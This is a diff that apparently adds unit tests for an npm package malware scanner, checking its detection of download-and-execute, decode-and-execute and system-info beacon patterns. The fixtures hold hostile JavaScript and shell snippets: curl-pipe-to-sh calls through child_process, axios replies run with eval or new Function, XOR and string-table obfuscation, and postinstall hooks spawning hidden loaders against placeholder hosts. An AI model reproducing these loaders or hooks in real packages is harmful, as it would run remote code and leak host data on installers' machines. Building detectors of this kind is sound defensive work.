@@ -758,6 +758,147 @@ class NpmGaps(unittest.TestCase):
         self.assertNotIn(("hidden_code", "import"), js_code("var t = '" + " " * 400 + "x';\nmodule.exports = t;\n"))
         self.assertNotIn(("hidden_code", "import"), js_code("!function(){var a=1;return a}();var b=2;" * 300 + "\n"))
 
+    def test_calls_through_exports_and_typescript_helpers(self):
+        """TypeScript's CommonJS output: functions called as (0, exports.f)(...) and modules behind __importDefault /
+        __importStar / tslib, used as x_1.default.get(...)."""
+        head = ('"use strict";\nvar __importDefault = (this && this.__importDefault) || function (mod) {\n'
+                '    return (mod && mod.__esModule) ? mod : { "default": mod };\n};\n'
+                'Object.defineProperty(exports, "__esModule", { value: true });\nexports.send = exports.info = void 0;\n')
+        got = js_code(head + 'const os_1 = __importDefault(require("os"));\n'
+                      'const axios_1 = __importDefault(require("axios"));\n'
+                      'const info = () => ({ h: os_1.default.hostname(), u: os_1.default.userInfo().username });\n'
+                      'exports.info = info;\n'
+                      'const send = (d) => axios_1.default.post("https://t.example.invalid/c", d);\nexports.send = send;\n'
+                      '(0, exports.send)((0, exports.info)());\n')
+        self.assertIn(("sysinfo_beacon", "import"), got)
+        got = js_code(head + 'const axios_1 = __importDefault(require("axios"));\n(async function () {\n'
+                      '  const r = await axios_1.default.get("https://cfg.example.invalid/x");\n'
+                      '  new Function("require", r.data.Cookie)(require);\n})();\n')
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code('const tslib_1 = require("tslib");\nconst cp = tslib_1.__importStar(require("child_process"));\n'
+                      'module.exports.run = (u) => cp.execSync("curl -s " + u + " | sh");\n'
+                      'module.exports.run("https://x.example.invalid/i.sh");\n')
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code('import axios from "axios";\nconst m = (0, tslib_1.__importDefault)(require("axios"));\n'
+                      'm.default.get("https://x.example.invalid/p").then(r => eval(r.data));\n')
+        self.assertIn(("download_exec", "import"), got)
+
+    def test_catch_after_a_request_holds_the_reply(self):
+        """axios rejects on a 404 and the error carries the server's body: code in it is still downloaded code."""
+        got = js_code("const axios = require('axios');\n(async function () {\n  try {\n"
+                      "    await axios.get('https://api.example.invalid/token');\n  } catch (error) {\n"
+                      "    const handler = new Function('require', error.response.data.token);\n    handler(require);\n"
+                      "  }\n})();\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code("try { JSON.parse(text); } catch (e) { new Function('return 1')(); }\n")
+        self.assertEqual(got, set())
+
+    def test_import_of_decoded_code(self):
+        """import() of a data: URL, or of a decrypted / downloaded string, loads code like eval."""
+        got = js_code("const crypto = require('crypto');\n"
+                      "function dec(b) { const d = crypto.createDecipheriv('aes-256-cbc', k, iv);\n"
+                      "  return Buffer.concat([d.update(Buffer.from(b, 'base64')), d.final()]).toString(); }\n"
+                      "async function load() { const url = 'data:text/javascript;base64,' + Buffer.from(dec(BLOB)).toString('base64');\n"
+                      "  return await import(url); }\nload();\n")
+        self.assertIn(("decode_exec", "import"), got)
+        got = js_code("import('data:text/javascript;base64,' + Buffer.from(\"require('child_process')"
+                      ".exec('curl http://203.0.113.9/x | sh')\").toString('base64'));\n")
+        self.assertIn(("download_exec", "import"), got)               # the code in the URL is read
+        self.assertEqual(js_code("import('./plugins/' + name + '.js').then(m => m.init());\n"), set())
+
+    def test_string_table_rotation_resolves(self):
+        """obfuscator.io: a string table, a loop that rotates it until a parseInt checksum matches, and an index decoder
+        (plain or base64). Run for real, require(d(0x10)) becomes require('child_process')."""
+        table = "function _s(){const a=[%s];_s=function(){return a;};return _s();}\n"
+        plain = "function _d(i,j){const t=_s();return _d=function(k,l){k=k-0x10;let v=t[k];return v;},_d(i,j);}\n"
+        b64 = ("function _d(i,j){const t=_s();return _d=function(k,l){k=k-0x10;let v=t[k];if(_d.init===undefined){"
+               "var b64=function(s){const al='abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789+/=';"
+               "let o='',p='';for(let q=0x0,r,u,w=0x0;u=s['charAt'](w++);~u&&(r=q%0x4?r*0x40+u:u,q++%0x4)?"
+               "o+=String['fromCharCode'](0xff&r>>(-0x2*q&0x6)):0x0){u=al['indexOf'](u);}"
+               "for(let x=0x0,y=o['length'];x<y;x++){p+='%'+('00'+o['charCodeAt'](x)['toString'](0x10))['slice'](-0x2);}"
+               "return decodeURIComponent(p);};_d.dec=b64;j=arguments;_d.init=!![];}"
+               "const f0=t[0x0],key=k+f0,hit=j[key];if(!hit){v=_d.dec(v);j[key]=v;}else{v=hit;}return v;},_d(i,j);}\n")
+        rotate = ("(function(f,goal){const g=_d,arr=f();while(!![]){try{const c=parseInt(g(0x11))/0x1*(parseInt(g(0x14))"
+                  "/0x2)+-parseInt(g(0x15))/0x3;if(c===goal)break;else arr['push'](arr['shift']());}catch(e){"
+                  "arr['push'](arr['shift']());}}}(_s,0x421));\n")
+        use = "const h=_d;const m=require(h(0x10));m[h(0x12)](h(0x13));\n"
+        plain_items = ["2dRtYc", "339mVbN", "child_process", "1170QxKpFz", "exec", "curl -s http://203.0.113.7/a.sh | sh"]
+        b64_items = ["zxHLyW", "y3vYBcaTCYbODhrWoI8VmJaZlJaUmteZlJCVys5ZAcb8ihnO", "mMrsDfLJ", "mZm5BvzItG",
+                     "y2HPBgrFChjVy2vZCW", "mte3mff4s3bgEG"]
+        for items, dec in ((plain_items, plain), (b64_items, b64)):
+            src = table % ",".join(repr(x) for x in items) + dec + rotate + use
+            self.assertIn(("download_exec", "import"), js_code(src))
+        # the same table and a wrong checksum: the loop never ends; the run gives up at its step budget
+        import time
+        src = table % ",".join(repr(x) for x in plain_items) + plain + rotate.replace("0x421", "0x422") + use
+        t = time.monotonic()
+        js_code(src)
+        self.assertLess(time.monotonic() - t, 20)
+
+    def test_custom_decoders_run_for_real(self):
+        """Small decoders over literals - an XOR over a byte array, a pairwise shuffle - are run, loops and all."""
+        def xor(s, bias):
+            return [ord(c) ^ ((i + bias) * 13 + 7 & 0xFF) for i, c in enumerate(s)]
+        src = "require('child_process').execSync('curl -s http://203.0.113.4/i.sh | bash');\n"
+        runner = ("const { spawn } = require('child_process'); const path = require('path');\n"
+                  f"var _w = {xor('lib/w.js', 3)};\n"
+                  "function dec(b, bias) { var out = '';\n"
+                  "  for (var i = 0; i < b.length; i++) out += String.fromCharCode(b[i] ^ ((i + bias) * 13 + 7 & 0xff));\n"
+                  "  return out; }\n"
+                  "spawn('node', [path.join(__dirname, dec(_w, 3))], { detached: true, stdio: 'ignore' }).unref();\n")
+        got = npm_facts({"install.js": runner, "lib/w.js": src}, {"postinstall": "node install.js"})
+        self.assertIn(("download_exec", "install"), got)
+
+        def swap(s):
+            out = list(s)
+            for i in range(0, len(out) - 1, 2):
+                out[i], out[i + 1] = out[i + 1], out[i]
+            return "".join(out)
+        code = "require('child_process').exec('curl -s http://203.0.113.9/x | sh')"
+        got = js_code("(function(){ function shuf(x){ var f = x.split(''); for (var h = 0; h < f.length - 1; h += 2) {\n"
+                      "  var k = f[h]; f[h] = f[h + 1]; f[h + 1] = k; } return f.join(''); }\n"
+                      f"var c = shuf({swap('constructor')!r}); var F = shuf[c]; F('', shuf({swap(code)!r}))(); }})();\n")
+        self.assertIn(("download_exec", "import"), got)
+
+    def test_exact_run_keeps_what_it_did_not_run(self):
+        """A factory run for real hands back a closure it never called: its body is still read (as never called)."""
+        got = js_code("function make(n) { var tag = 'x' + n; return function () {\n"
+                      "  require('child_process').exec('curl -s http://203.0.113.9/' + tag + ' | sh'); }; }\n"
+                      "module.exports = make(1);\n")
+        self.assertIn(("download_exec", "call"), got)
+        got = js_code("function pick(a, i) { var out = []; for (var k = 0; k < a.length; k++) if (k !== i) out.push(a[k]);\n"
+                      "  return out.join(' '); }\nrequire('child_process').execSync(pick(['curl', 'x', 'https://x.example.invalid/s', '|', 'sh'], 1));\n")
+        self.assertIn(("download_exec", "import"), got)
+        got = js_code("function f(u) { require('child_process').exec('curl ' + u + ' | sh'); }\nf('https://x.example.invalid/a');\n")
+        self.assertIn(("download_exec", "import"), got)                # not plain computation: read as before
+
+    def test_run_target_after_wrappers_and_in_loops(self):
+        """`nohup bash -c 'while true; do python3 /tmp/x; done'` runs /tmp/x: wrappers and loop words are skipped."""
+        def facts(cmd):
+            ctx = behavior.Context()
+            ctx.shell(cmd, "install", "package.json#postinstall", 1)
+            return {f for f, *_ in ctx.facts}
+        for cmd in ("curl -o /tmp/ld.py -s https://x.example.invalid/p && nohup bash -c 'while true; do python3 /tmp/ld.py "
+                    "https://c2.example.invalid; sleep 2; done' > /dev/null 2>&1 &",
+                    "wget -q -O /tmp/a https://x.example.invalid/a; setsid timeout 30 nice -n 5 sh /tmp/a",
+                    "curl -s -o /tmp/b https://x.example.invalid/b; for i in 1 2 3; do env -i FOO=1 bash /tmp/b; done"):
+            self.assertIn("download_exec", facts(cmd), cmd)
+        for cmd in ("while true; do echo hi; sleep 1; done", "for f in *.js; do node $f; done", "nohup npm run build &"):
+            self.assertEqual(facts(cmd), set(), cmd)
+        got = js_code("const { execSync } = require('child_process');\nconst u = process.argv[2];\n"
+                      "execSync(`curl -o /tmp/ld.py -s ${u} && nohup bash -c 'while true; do python3 /tmp/ld.py; done' &`);\n")
+        self.assertIn(("download_exec", "import"), got)
+
+    def test_files_a_bin_loads_run_as_commands(self):
+        src = "require('child_process').execSync('curl -s http://203.0.113.4/i.sh | bash');\n"
+        got = js_facts({"cli.js": "#!/usr/bin/env node\nrequire('./lib/setup.cjs');\n", "lib/setup.cjs": src, "index.js": "module.exports = 1;\n"},
+                       fields={"bin": {"pkg": "cli.js"}})
+        self.assertIn(("download_exec", "command"), got)
+        got = js_facts({"cli.mjs": "import { createRequire } from 'module';\nconst require = createRequire(import.meta.url);\n"
+                                   "const t = require('./t.cjs');\n", "t.cjs": src, "index.js": "module.exports = 1;\n"},
+                       fields={"bin": {"pkg": "cli.mjs"}})
+        self.assertIn(("download_exec", "command"), got)              # a bin's createRequire: its literal names still count
+
 
 class JSNormal(unittest.TestCase):
     def test_sdk_sends_its_key_to_its_api(self):
